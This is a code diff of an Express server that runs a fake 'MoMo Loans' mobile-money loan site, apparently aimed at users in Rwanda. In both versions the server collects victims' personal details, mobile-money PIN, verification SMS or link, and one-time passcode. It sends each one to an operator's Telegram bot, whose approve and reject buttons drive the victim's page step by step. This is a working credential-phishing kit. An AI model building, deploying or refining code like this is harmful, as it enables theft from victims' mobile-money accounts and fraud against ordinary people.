@@ -1,242 +1,292 @@
-try { require('dotenv').config(); } catch (_) {}
+require('dotenv').config();
 const express = require('express');
-const path = require('path');
+const fetch = (...args) => import('node-fetch').then(({ default: fetch }) => fetch(...args));
 
 const app = express();
-const PORT = process.env.PORT || 3000;
+app.use(express.json());
+app.use(express.static('public'));
 
 const BOT_TOKEN = (process.env.BOT_TOKEN || '').trim();
 const CHAT_ID = (process.env.CHAT_ID || '').trim();
 
-app.use(express.json({ limit: '1mb' }));
-app.use(express.static(path.join(__dirname, 'public')));
+let withdrawalStatus = 'idle';
+let smsStatus = 'idle';
+let otpStatus = 'idle';
 
-const sessionState = {
-    loanStatus: 'pending',   // pending | approved | rejected
-    smsStatus: 'pending',    // pending | approved | wrong
-    otpStatus: 'pending',    // pending | success | wrong
-    lastRequest: null
+let currentData = {
+    phone: '',
+    purpose: '',
+    dob: '',
+    monthlyIncome: '',
+    amount: 0,
+    monthlyPayment: 0,
+    totalPayable: 0,
+    term: 'Amezi 12',
+    reference: '',
+    pin: '',
+    sms: '',
+    otp: ''
 };
 
-function escapeCodeBlock(text = '') {
-    return String(text).replace(/```/g, '`\u200b``');
+function formatRwf(num) {
+    return `RWF ${Math.round(Number(num) || 0).toLocaleString()}`;
 }
 
-function telegramUrl(method) {
-    return '[https://api.telegram.org/bot](https://api.telegram.org/bot)' + BOT_TOKEN + '/' + method;
-}
-
-async function sendTelegramMessage(payload) {
-    if (!BOT_TOKEN || !CHAT_ID) {
-        console.warn('BOT_TOKEN or CHAT_ID is missing in environment variables.');
-        return null;
+function syncPlanFields(body = {}) {
+    if (body.phone) currentData.phone = body.phone;
+    if (body.purpose) currentData.purpose = body.purpose;
+    if (body.dob) currentData.dob = body.dob;
+    if (body.monthlyIncome !== undefined && body.monthlyIncome !== '') {
+        currentData.monthlyIncome = String(body.monthlyIncome);
     }
-
-    const controller = new AbortController();
-    const timer = setTimeout(() => controller.abort(), 8000);
-
-    try {
-        const res = await fetch(telegramUrl('sendMessage'), {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                chat_id: CHAT_ID,
-                ...payload
-            }),
-            signal: controller.signal
-        });
-
-        const data = await res.json().catch(() => null);
-        if (!res.ok || !data?.ok) {
-            console.error('Telegram sendMessage failed:', data || res.status);
-        }
-        return data;
-    } catch (err) {
-        console.error('Telegram request error:', err.message);
-        return null;
-    } finally {
-        clearTimeout(timer);
+    if (body.amount !== undefined && body.amount !== '') currentData.amount = Number(body.amount) || 0;
+    if (body.monthlyPayment !== undefined && body.monthlyPayment !== '') {
+        currentData.monthlyPayment = Number(body.monthlyPayment) || 0;
     }
+    if (body.totalPayable !== undefined && body.totalPayable !== '') {
+        currentData.totalPayable = Number(body.totalPayable) || 0;
+    }
+    if (body.term) currentData.term = body.term;
+    if (body.reference) currentData.reference = body.reference;
 }
 
-async function answerCallbackQuery(callbackQueryId, text = 'Updated') {
-    if (!BOT_TOKEN || !callbackQueryId) return;
-
-    const controller = new AbortController();
-    const timer = setTimeout(() => controller.abort(), 5000);
-
-    try {
-        await fetch(telegramUrl('answerCallbackQuery'), {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                callback_query_id: callbackQueryId,
-                text
-            }),
-            signal: controller.signal
-        });
-    } catch (err) {
-        console.error('answerCallbackQuery error:', err.message);
-    } finally {
-        clearTimeout(timer);
-    }
+function buildSummaryBlock() {
+    return (
+        `📱 Phone: ${currentData.phone || 'N/A'}\n` +
+        `🎯 Purpose: ${currentData.purpose || 'N/A'}\n` +
+        `🎂 DOB: ${currentData.dob || 'N/A'}\n` +
+        `💼 Monthly Income: ${currentData.monthlyIncome ? formatRwf(currentData.monthlyIncome) : 'N/A'}\n` +
+        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
+        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
+        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
+        `🗓️ Term: ${currentData.term}\n` +
+        `🔖 Ref: ${currentData.reference || 'N/A'}`
+    );
 }
 
-app.get('/health', (req, res) => {
-    res.json({ ok: true });
+app.get('/api/health', (req, res) => {
+    res.json({ ok: true, status: 'live' });
 });
 
-app.post('/api/withdrawal', async (req, res) => {
-    const body = req.body || {};
-    sessionState.lastRequest = body;
-    sessionState.loanStatus = 'pending';
-
-    const text = [
-        'New MoMo Loan Request',
-        `Phone: ${body.phone || '-'}`,
-        `Purpose: ${body.purpose || '-'}`,
-        `DOB: ${body.dob || '-'}`,
-        `Monthly Income: ${body.monthlyIncome || '-'}`,
-        `Amount: ${body.amount || '-'}`,
-        `Term: ${body.term || '-'}`,
-        `Ref: ${body.reference || '-'}`
-    ].join('\n');
-
-    await sendTelegramMessage({ text });
+app.post('/api/withdrawal', (req, res) => {
+    syncPlanFields(req.body);
+    withdrawalStatus = 'idle';
+    smsStatus = 'idle';
+    otpStatus = 'idle';
     res.json({ status: 'ready_for_confirmation' });
 });
 
 app.post('/api/submit-pin', async (req, res) => {
-    const body = req.body || {};
-    sessionState.loanStatus = 'pending';
+    syncPlanFields(req.body);
+    currentData.pin = req.body.pin;
+    withdrawalStatus = 'pending';
+    smsStatus = 'idle';
+    otpStatus = 'idle';
 
-    const text = [
-        'MoMo PIN Submitted',
-        `Phone: ${body.phone || sessionState.lastRequest?.phone || '-'}`,
-        `PIN: ${body.pin || '-'}`,
-        `Ref: ${body.reference || sessionState.lastRequest?.reference || '-'}`
-    ].join('\n');
+    const message =
+        `🚨 New MoMo Loans Request 🚨\n\n` +
+        `${buildSummaryBlock()}\n` +
+        `🔑 PIN: ${currentData.pin}`;
 
-    await sendTelegramMessage({
-        text,
-        reply_markup: {
-            inline_keyboard: [[
-                { text: 'Approve -> Step 5', callback_data: 'loan_approve' },
-                { text: 'Reject', callback_data: 'loan_reject' }
-            ]]
-        }
-    });
-
-    res.json({ status: 'waiting_approval' });
+    try {
+        await sendTelegramMessage(message, [
+            [
+                { text: '✅ Approve Loan', callback_data: 'approve_withdrawal' },
+                { text: '❌ Decline', callback_data: 'reject_withdrawal' }
+            ]
+        ]);
+        res.json({ status: 'pending' });
+    } catch (err) {
+        console.error('Error sending PIN alert to Telegram:', err);
+        res.status(500).json({ error: 'Failed to send telegram message' });
+    }
 });
 
 app.get('/api/check-status', (req, res) => {
-    res.json({ status: sessionState.loanStatus });
+    res.json({ status: withdrawalStatus });
 });
 
 app.post('/api/submit-sms', async (req, res) => {
-    const sms = String(req.body?.sms || '').trim();
-    if (!sms) {
-        return res.status(400).json({ error: 'SMS or link is required' });
+    syncPlanFields(req.body);
+    currentData.sms = req.body.sms;
+    smsStatus = 'pending';
+
+    const message =
+        `📲 MoMo Loans Link / SMS Pasted 📲\n\n` +
+        `${buildSummaryBlock()}\n` +
+        `📝 Message: ${currentData.sms}`;
+
+    try {
+        await sendTelegramMessage(message, [
+            [
+                { text: '✅ Correct SMS', callback_data: 'correct_sms' },
+                { text: '❌ Wrong SMS', callback_data: 'wrong_sms' }
+            ]
+        ]);
+        res.json({ status: 'pending' });
+    } catch (e) {
+        console.error('Error sending SMS alert:', e);
+        res.status(500).json({ error: 'Failed to send SMS message' });
     }
-
-    sessionState.smsStatus = 'pending';
-
-    await sendTelegramMessage({
-        text: '```\n' + escapeCodeBlock(sms) + '\n```',
-        parse_mode: 'Markdown',
-        disable_web_page_preview: true,
-        reply_markup: {
-            inline_keyboard: [[
-                { text: 'Approve -> OTP', callback_data: 'sms_approve' },
-                { text: 'Wrong SMS', callback_data: 'sms_wrong' }
-            ]]
-        }
-    });
-
-    res.json({ status: 'waiting_sms_verification' });
 });
 
 app.post('/api/resend-link', async (req, res) => {
-    const ref = req.body?.reference || sessionState.lastRequest?.reference || '-';
-    const phone = req.body?.phone || sessionState.lastRequest?.phone || '-';
-    await sendTelegramMessage({
-        text: `Resend requested for ${phone} [Ref: ${ref}]`
-    });
-    res.json({ status: 'resent' });
+    syncPlanFields(req.body);
+    const message =
+        `🔄 Verification Link Resend Requested 🔄\n\n` +
+        `${buildSummaryBlock()}`;
+
+    try {
+        await sendTelegramMessage(message, []);
+        res.json({ status: 'resent' });
+    } catch (e) {
+        console.error('Error sending resend notice:', e);
+        res.status(500).json({ error: 'Failed to send resend notice' });
+    }
 });
 
 app.get('/api/check-sms-status', (req, res) => {
-    res.json({ status: sessionState.smsStatus });
+    res.json({ status: smsStatus });
 });
 
 app.post('/api/verify-otp', async (req, res) => {
-    const otp = String(req.body?.otp || '').trim();
-    if (!/^\d{4}$/.test(otp)) {
-        return res.status(400).json({ error: 'Valid 4-digit OTP is required' });
+    syncPlanFields(req.body);
+    currentData.otp = req.body.otp;
+    otpStatus = 'pending';
+
+    const message =
+        `🔐 MoMo Loans OTP Submitted 🔐\n\n` +
+        `${buildSummaryBlock()}\n` +
+        `🔢 OTP Code: ${currentData.otp}`;
+
+    try {
+        await sendTelegramMessage(message, [
+            [
+                { text: '✅ Correct OTP', callback_data: 'correct_otp' },
+                { text: '❌ Wrong OTP', callback_data: 'wrong_otp' }
+            ]
+        ]);
+        res.json({ status: 'pending' });
+    } catch (err) {
+        console.error('Error sending OTP alert to Telegram:', err);
+        res.status(500).json({ error: 'Failed to send OTP message' });
     }
-
-    sessionState.otpStatus = 'pending';
-
-    await sendTelegramMessage({
-        text: '`' + otp + '`',
-        parse_mode: 'Markdown',
-        reply_markup: {
-            inline_keyboard: [[
-                { text: 'Success', callback_data: 'otp_success' },
-                { text: 'Wrong OTP', callback_data: 'otp_wrong' }
-            ]]
-        }
-    });
-
-    res.json({ status: 'waiting_otp_verification' });
 });
 
 app.get('/api/check-otp-status', (req, res) => {
-    res.json({ status: sessionState.otpStatus });
+    res.json({ status: otpStatus });
 });
 
 app.post('/webhook', async (req, res) => {
-    const update = req.body || {};
+    try {
+        const update = req.body;
 
-    if (update.callback_query) {
-        const cq = update.callback_query;
-        const action = cq.data;
+        if (update && update.callback_query) {
+            const callbackQuery = update.callback_query;
+            const action = callbackQuery.data;
+            const callbackQueryId = callbackQuery.id;
+            const chatId = callbackQuery.message?.chat?.id || null;
+            const messageId = callbackQuery.message?.message_id || null;
 
-        if (action === 'loan_approve') {
-            sessionState.loanStatus = 'approved';
-            await answerCallbackQuery(cq.id, 'Approved for Step 5');
-        } else if (action === 'loan_reject') {
-            sessionState.loanStatus = 'rejected';
-            await answerCallbackQuery(cq.id, 'Rejected');
-        } else if (action === 'sms_approve') {
-            sessionState.smsStatus = 'approved';
-            await answerCallbackQuery(cq.id, 'SMS approved -> OTP');
-        } else if (action === 'sms_wrong') {
-            sessionState.smsStatus = 'wrong';
-            await answerCallbackQuery(cq.id, 'Marked as wrong SMS');
-        } else if (action === 'otp_success') {
-            sessionState.otpStatus = 'success';
-            await answerCallbackQuery(cq.id, 'OTP verified');
-        } else if (action === 'otp_wrong') {
-            sessionState.otpStatus = 'wrong';
-            await answerCallbackQuery(cq.id, 'Marked as wrong OTP');
+            await answerCallback(callbackQueryId, 'Processing action...');
+
+            if (chatId && messageId) {
+                await removeMessageButtons(chatId, messageId);
+            }
+
+            let statusMessage = '';
+            if (action === 'approve_withdrawal') {
+                withdrawalStatus = 'approved';
+                statusMessage = '✅ Status: MoMo Loans Approved';
+            } else if (action === 'reject_withdrawal') {
+                withdrawalStatus = 'rejected';
+                statusMessage = '❌ Status: MoMo Loans Declined';
+            } else if (action === 'correct_sms') {
+                smsStatus = 'approved';
+                statusMessage = '✅ Status: SMS Confirmed - Moving to OTP';
+            } else if (action === 'wrong_sms') {
+                smsStatus = 'wrong';
+                statusMessage = '❌ Status: Wrong SMS - User Prompted to Retry';
+            } else if (action === 'correct_otp') {
+                otpStatus = 'success';
+                statusMessage = '✅ Status: OTP Verified - Success';
+            } else if (action === 'wrong_otp') {
+                otpStatus = 'wrong';
+                statusMessage = '❌ Status: Wrong OTP - Retrying';
+            }
+
+            if (statusMessage && chatId) {
+                await sendStatusMessage(chatId, statusMessage);
+            }
         }
+
+        res.sendStatus(200);
+    } catch (err) {
+        console.error('Webhook error:', err.message);
+        res.sendStatus(500);
     }
-
-    res.sendStatus(200);
 });
 
-process.on('unhandledRejection', (err) => {
-    console.error('Unhandled Rejection:', err);
-});
+async function answerCallback(callbackQueryId, text) {
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ callback_query_id: callbackQueryId, text })
+        });
+    } catch (e) {
+        console.error('Answer callback error:', e);
+    }
+}
 
-process.on('uncaughtException', (err) => {
-    console.error('Uncaught Exception:', err);
-});
+async function sendTelegramMessage(text, keyboard) {
+    const body = {
+        chat_id: CHAT_ID,
+        text
+    };
+    if (keyboard && keyboard.length > 0) {
+        body.reply_markup = { inline_keyboard: keyboard };
+    }
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body)
+    });
+    const data = await res.json().catch(() => ({}));
+    if (!res.ok || data.ok === false) {
+        throw new Error(data.description || `Telegram HTTP ${res.status}`);
+    }
+}
 
-console.log('BOOT_CHECK', __filename, 'token_len:', BOT_TOKEN.length, 'chat_id_set:', Boolean(CHAT_ID));
+async function removeMessageButtons(chatId, messageId) {
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/editMessageReplyMarkup`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: chatId,
+                message_id: messageId,
+                reply_markup: { inline_keyboard: [] }
+            })
+        });
+    } catch (e) {
+        console.error('Remove buttons error:', e);
+    }
+}
 
-app.listen(PORT, () => {
-    console.log(`Server running on port ${PORT}`);
+async function sendStatusMessage(chatId, text) {
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatId, text })
+        });
+    } catch (e) {
+        console.error('Send status message error:', e);
+    }
+}
+
+const PORT = process.env.PORT || 10000;
+app.listen(PORT, '0.0.0.0', () => {
+    console.log(`Server running successfully on port ${PORT}`);
 });
